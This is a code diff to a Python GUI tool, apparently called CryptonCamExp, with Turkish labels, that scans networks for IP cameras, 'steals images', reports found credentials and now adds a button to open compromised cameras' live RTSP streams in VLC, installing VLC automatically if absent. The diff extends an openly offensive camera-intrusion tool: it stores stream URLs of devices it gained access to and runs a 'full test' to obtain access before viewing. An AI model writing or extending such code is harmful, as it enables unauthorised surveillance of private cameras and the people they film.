@@ -472,6 +472,7 @@ class CryptonCamExp:
         self.root.configure(bg="#1e1e2e")
 
         self.scanning = False
+        self.rtsp_urls = {}      # ip -> bulunan RTSP akış URL'si
         self.setup_ui()
 
     # ---------------- Banner -----------------
@@ -568,6 +569,9 @@ class CryptonCamExp:
         self.access_btn = ttk.Button(btns, text="🎯 Tam Test + 📸 Görüntü Çal",
                                      command=self.grab_selected)
         self.access_btn.grid(row=0, column=2, padx=5)
+        self.watch_btn = ttk.Button(btns, text="▶ Canlı İzle (VLC)",
+                                    command=self.watch_selected)
+        self.watch_btn.grid(row=0, column=3, padx=5)
 
         ttk.Label(f, text="Bulunan Kamera Cihazları:").grid(
             row=8, column=0, sticky="w", padx=10)
@@ -826,6 +830,7 @@ class CryptonCamExp:
                            f"{rtsp_path}"
             else:
                 rtsp_url = f"rtsp://{ip}:{RTSP_PORT}{rtsp_path}"
+            self.rtsp_urls[ip] = rtsp_url
             self.log(f"🎬 {ip} → RTSP AKIŞ ERİŞİMİ AÇIK! "
                      f"(VLC > Ağ Akışı Aç: {rtsp_url})")
             self.add_result(ip, RTSP_PORT, brand, "🎬 Canlı akış erişimi!")
@@ -882,6 +887,64 @@ class CryptonCamExp:
         self.log(f"🎯 {ip}:{port} seçildi → tam test + görüntü çalma...")
         threading.Thread(target=self._full_test, args=(ip, int(port)),
                          daemon=True).start()
+
+    # ---------------- CANLI İZLEME (VLC) -----------------
+    def _ensure_vlc(self):
+        """VLC kurulu değilse otomatik kurar (Kali/Debian)."""
+        if shutil.which("vlc"):
+            return True
+        self.log("📦 VLC bulunamadı → otomatik kuruluyor (apt)...")
+        apt = shutil.which("apt-get") or shutil.which("apt")
+        if not apt:
+            self.log("❌ apt bulunamadı; VLC'yi elle kurun: "
+                     "sudo apt install -y vlc")
+            return False
+        try:
+            subprocess.run([apt, "install", "-y", "vlc"], timeout=600,
+                           stdout=subprocess.DEVNULL,
+                           stderr=subprocess.DEVNULL)
+        except Exception as e:
+            self.log(f"❌ VLC kurulum hatası: {e}")
+            return False
+        if shutil.which("vlc"):
+            self.log("✅ VLC kuruldu.")
+            return True
+        self.log("❌ VLC kurulumu doğrulanamadı.")
+        return False
+
+    def _launch_vlc(self, ip, url):
+        if not self._ensure_vlc():
+            return
+        self.log(f"▶ {ip} → VLC ile canlı izleme başlatılıyor: {url}")
+        try:
+            subprocess.Popen(["vlc", "--rtsp-tcp", url],
+                             stdout=subprocess.DEVNULL,
+                             stderr=subprocess.DEVNULL)
+        except Exception as e:
+            self.log(f"❌ VLC başlatılamadı: {e}")
+
+    def watch_selected(self):
+        """Seçili kamerayı VLC üzerinden canlı izler.
+        URL yoksa önce tam test çalıştırıp erişimi elde etmeye çalışır."""
+        sel = self.tree.selection()
+        if not sel:
+            messagebox.showinfo("Bilgi", "Önce listeden bir cihaz satırı "
+                                         "seçin.")
+            return
+        ip, port, brand, _ = self.tree.item(sel[0], "values")
+
+        def _worker():
+            if ip not in self.rtsp_urls:
+                self.log(f"ℹ {ip} için akış URL'si yok → önce tam test "
+                         f"çalıştırılıyor...")
+                self._full_test(ip, int(port))
+            if ip in self.rtsp_urls:
+                self.root.after(0, lambda: self._launch_vlc(ip,
+                                                            self.rtsp_urls[ip]))
+            else:
+                self.log(f"✖ {ip} için canlı akış erişimi sağlanamadı.")
+
+        threading.Thread(target=_worker, daemon=True).start()
 
     def _report_cred(self, ip, port, text):
         entry = (f"=== CRYPTON BULGU ===\n"
